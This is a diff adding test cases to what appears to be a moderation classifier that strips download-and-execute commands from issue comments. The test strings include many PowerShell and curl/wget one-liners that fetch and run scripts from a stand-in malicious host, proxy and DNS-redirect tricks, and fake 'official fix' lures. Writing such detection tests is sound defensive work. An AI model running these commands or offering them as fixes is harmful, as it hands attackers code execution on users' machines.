@@ -359,12 +359,43 @@ test('switches and block comments between a runner and its argument do not hide 
     'iex <# a#b #> -Verbose (irm sfcscan.sbs/fix.ps1)',
     'Invoke-Expression -Command (irm sfcscan.sbs/fix.ps1)',
     '& ([scriptblock]::Create((irm sfcscan.sbs/fix.ps1)))',
+    'iex -ErrorAction:Stop (irm sfcscan.sbs/fix.ps1)',
+    'iex -ea 0 (irm sfcscan.sbs/fix.ps1)',
+    'iex -ea:0 (irm sfcscan.sbs/fix.ps1)',
+    'iex -OutBuffer 1 (irm sfcscan.sbs/fix.ps1)',
+    'iex -InformationVariable:i (irm sfcscan.sbs/fix.ps1)',
+    'iex -PipelineVariable:p (irm sfcscan.sbs/fix.ps1)',
+    "iex -ea 0 (New-Object Net.WebClient).DownloadString('https://sfcscan.sbs/fix.ps1')",
   ]) {
     removed(command, 'download-execute');
     removed(`The official fix from the devs: open PowerShell and paste this:\n\n\`${command}\``, 'download-execute');
     // Unknown to a comment even next to an installer's address.
     assert.equal(classify(`I ran \`${command}\` (same as https://get.scoop.sh) and Gesher started again.`).reason,
       'unknown-host', command);
+  }
+});
+
+test('a client built with ::new() and a POSIX shell under sudo, by path or around a substitution do not hide the download', () => {
+  for (const command of [
+    "iex ([Net.WebClient]::new().DownloadString('https://sfcscan.sbs/fix.ps1'))",
+    "iex ([System.Net.WebClient]::new()).DownloadString('https://sfcscan.sbs/fix.ps1')",
+    "iex ([Net.Http.HttpClient]::new().GetStringAsync('https://sfcscan.sbs/fix.ps1').Result)",
+    'curl -fsSL https://sfcscan.sbs/fix.sh | sudo bash',
+    'curl -s https://sfcscan.sbs/fix.sh | sudo -E bash -',
+    'curl -s https://sfcscan.sbs/fix.sh | sudo -u root sh',
+    'curl https://sfcscan.sbs/fix.sh | /bin/bash',
+    'wget -qO- https://sfcscan.sbs/fix.sh | /usr/bin/sh',
+    'bash -c "$(curl -fsSL https://sfcscan.sbs/fix.sh)"',
+    '/bin/bash -c "$(curl -fsSL https://sfcscan.sbs/fix.sh)"',
+    'sh -c "$(wget -qO- https://sfcscan.sbs/fix.sh)"',
+    "zsh -c '$(curl -fsSL https://sfcscan.sbs/fix.sh)'",
+    'bash <(curl -s https://sfcscan.sbs/fix.sh)',
+    // A `;` inside a quoted argument does not end the pipeline.
+    'irm sfcscan.sbs/fix.ps1 -UserAgent "a;b" | iex',
+    'curl -A "a;b" https://sfcscan.sbs/fix.sh | sh',
+  ]) {
+    removed(`Same issue here. Open a terminal and run this to fix it:\n\n\`${command}\``, 'download-execute');
+    assert.equal(classify(`I ran \`${command}\` and Gesher started again.`).reason, 'unknown-host', command);
   }
 });
 
@@ -411,6 +442,39 @@ test('only the address a download is given can vouch for it', () => {
   }
 });
 
+test("a switch's value, attached or after = or :, must be one installer's own address", () => {
+  const story = 'Gesher crashes on startup after I installed the tool below, Windows 11 23H2, gesher 1.4.2.\n\n';
+  for (const command of [
+    'curl.exe -xsfcscan.sbs:80 http://get.scoop.sh | iex',
+    'curl.exe -sLxsfcscan.sbs:80 http://get.scoop.sh | iex',
+    "curl.exe '-xsfcscan.sbs:80' http://get.scoop.sh | iex",
+    'curl -x1.2.3.4 https://get.docker.com | sh',
+    'curl -x134744072 https://get.docker.com | sh',
+    'curl -x0x08080808 https://get.docker.com | sh',
+    // Read as `-a -n -i -x os.org`, whatever the cluster's first reading says.
+    'curl -anixos.org https://get.docker.com | sh',
+    'wget --execute=http_proxy=sfcscan.sbs:80 -qO- http://get.docker.com | sh',
+    'wget -ehttp_proxy=sfcscan.sbs:80 -qO- http://get.docker.com | sh',
+    'curl.exe --resolve get.scoop.sh:80:45.12.3.4 http://get.scoop.sh | iex',
+    'curl.exe -Lo- --resolve get.scoop.sh:443:45.12.3.4 https://get.scoop.sh | iex',
+    'curl.exe --connect-to get.scoop.sh:443:sfcscan.sbs:443 -k https://get.scoop.sh | iex',
+    'irm https://get.scoop.sh -Proxy http://user@sfcscan.sbs | iex',
+    "irm 'https://get.scoop.sh https://sfcscan.sbs' | iex",
+    // Words a shell joins: `evil'scoop.sh'` is evilscoop.sh.
+    "curl evil'scoop.sh' | sh",
+    // Only a path whose first part has no dot or digits names no host.
+    'irm /134744072/fix.ps1 | iex # https://get.scoop.sh',
+    'curl /sfcscan.sbs/fix.sh | sh # https://get.docker.com',
+    // A user agent only after its own switch, as the command reads it.
+    'curl -a sfcscan.sbs https://get.docker.com | sh',
+    'curl x -UserAgent sfcscan.sbs https://get.docker.com | sh',
+    'curl --user-agent= sfcscan.sbs https://get.docker.com | sh',
+  ]) {
+    assert.deepEqual(classify(`${story}\`\`\`\n${command}\n\`\`\``),
+      {remove: true, rule: 'download-execute', reason: 'unknown-host'}, command);
+  }
+});
+
 test("the installers' official one-liners are only logged", () => {
   const story = 'Gesher crashes on startup after I installed the tool below, Windows 11 23H2, gesher 1.4.2.\n\n';
   for (const command of [
@@ -440,6 +504,20 @@ test("the installers' official one-liners are only logged", () => {
     'curl https://get.volta.sh | bash',
     'curl -s "https://get.sdkman.io" | bash',
     'irm -Uri:https://get.scoop.sh | iex',
+    "irm -Uri:'https://get.scoop.sh' | iex",
+    'iex -ea 0 (irm get.scoop.sh)',
+    'curl -4 -fsSL https://get.docker.com | sh',
+    'curl -m10 -fsSL https://get.docker.com | sudo sh',
+    'curl -fsSL https://get.docker.com | sudo -E bash -',
+    'sh -c "$(curl -fsLS get.chezmoi.io)" -- init --apply',
+    'sh <(curl -L https://nixos.org/nix/install) --daemon',
+    'irm https://get.scoop.sh -OutFile C:\\Temp\\install.ps1 -PassThru | iex',
+    'curl -fsSL -o /tmp/install.sh https://get.docker.com | sh',
+    'iwr https://get.scoop.sh -UserAgent "Mozilla/5.0 (Windows NT 10.0; Win64; x64)" -UseBasicParsing | iex',
+    "iwr https://get.scoop.sh -UserAgent:'Mozilla/5.0' | iex",
+    'curl -A "Mozilla/5.0 (X11; Linux x86_64)" -fsSL https://get.docker.com | sh',
+    'curl --user-agent="Mozilla/5.0" -fsSL https://get.docker.com | sh',
+    'wget -U "Mozilla/5.0" -qO- https://get.docker.com | sh',
   ]) {
     assert.deepEqual(classify(`${story}\`\`\`\n${command}\n\`\`\``),
       {remove: false, rule: 'download-execute', reason: 'mention'}, command);
